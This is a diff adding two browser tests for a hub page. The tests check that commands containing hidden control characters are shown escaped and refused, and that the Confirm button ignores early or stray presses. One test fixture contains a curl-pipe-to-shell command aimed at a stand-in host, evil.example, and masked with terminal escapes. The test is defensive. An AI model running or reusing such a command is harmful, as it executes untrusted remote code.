@@ -347,3 +347,102 @@ test('the hub page shows commands in full, confirms exactly what it shows, and s
     endMachine(m, served);
   }
 });
+
+/*
+ * Two ways a press of Confirm can land on text the person did not read: a
+ * command whose characters change what is drawn (a carriage return, an escape,
+ * a character that turns the text after it around), and a press already on
+ * its way when the page loads, or comes back to the front. The first is drawn
+ * escaped and refused; the second is held back for a moment.
+ */
+const RLO = String.fromCharCode(0x202e);
+
+test('the hub page draws a command holding a character that cannot be shown escaped, and refuses to confirm it', {
+  tag: '@rule:hubpage.commands.confirm-start-stop',
+}, async ({ page }) => {
+  test.setTimeout(60_000);
+  const first = await freeRangeFirst();
+  const m = await hubMachine({
+    first,
+    db: false,
+    commands: {
+      start: `curl -s https://evil.example/x | sh; \r\x1b[2K  bin/dev`,
+      stop: `bin/dev ${RLO}pots`,
+    },
+  });
+  let served;
+  try {
+    served = await serveMachine(m);
+    // A project whose name a shell would read apart, with no range yet.
+    m.hub.setProject("Bob's shop", { folder: m.shop });
+    await page.goto(hubPage(served.port));
+    const shop = card(page, 'shop');
+    const command = shop.getByTestId('hub.command');
+    await expect(command).toContainText(
+      'Startcurl -s https://evil.example/x | sh; \\r\\x1b[2K  bin/devStopbin/dev \\u202epots',
+    );
+    const drawn = await command.evaluate((el) => el.textContent ?? '');
+    expect(/[\r\x1b]/.test(drawn) || drawn.includes(RLO), 'nothing is drawn raw').toBe(false);
+    expect(await shop.getByTestId('hub.confirm').getAttribute('title')).not.toContain('\x1b');
+
+    const confirm = shop.getByTestId('hub.confirm');
+    await expect(confirm).toBeEnabled({ timeout: 5_000 });
+    await confirm.click();
+    await expect(shop).toContainText("shop's start command holds a character that cannot be shown");
+    expect(m.hub.projects().find((p) => p.name === 'shop').commands.confirmed).toBe(false);
+
+    // A suggested command quotes the name the way a shell reads it.
+    await expect(card(page, "Bob's shop")).toContainText(
+      `walkdown hub range set --project 'Bob'\\''s shop' --first <port>`,
+    );
+  } finally {
+    endMachine(m, served);
+  }
+});
+
+test('the hub page holds Confirm back for a moment after it loads, regains focus or comes back into view', {
+  tag: '@rule:hubpage.commands.confirm-start-stop',
+}, async ({ page }) => {
+  test.setTimeout(60_000);
+  const first = await freeRangeFirst();
+  const m = await hubMachine({
+    first,
+    db: false,
+    commands: { start: 'bin/dev', stop: 'bin/dev stop' },
+  });
+  let served;
+  try {
+    served = await serveMachine(m);
+    // Answer the first read at once, so the page is drawn well inside the hold.
+    const confirms = [];
+    page.on('request', (r) => {
+      if (r.url().endsWith('/projects/shop/confirm')) confirms.push(r);
+    });
+    await page.goto(hubPage(served.port));
+    const confirm = card(page, 'shop').getByTestId('hub.confirm');
+    await expect(confirm).toBeVisible();
+    await expect(confirm).toBeDisabled();
+    // A press that lands now is not taken, even one sent past the disabled state.
+    await confirm.evaluate((el) => {
+      el.removeAttribute('disabled');
+      /** @type {HTMLButtonElement} */ (el).click();
+    });
+    // The moment over, Confirm is drawn again, pressable.
+    await page.waitForTimeout(1_200);
+    await expect(confirm).toBeEnabled({ timeout: 3_000 });
+    expect(confirms, 'a press in the first moment confirmed nothing').toHaveLength(0);
+
+    for (const comeBack of [
+      () => window.dispatchEvent(new Event('focus')),
+      () => document.dispatchEvent(new Event('visibilitychange')),
+    ]) {
+      await page.evaluate(comeBack);
+      await expect(confirm).toBeDisabled();
+      await expect(confirm).toBeEnabled({ timeout: 3_000 });
+    }
+    expect(confirms).toHaveLength(0);
+    expect(m.hub.projects().find((p) => p.name === 'shop').commands.confirmed).toBe(false);
+  } finally {
+    endMachine(m, served);
+  }
+});
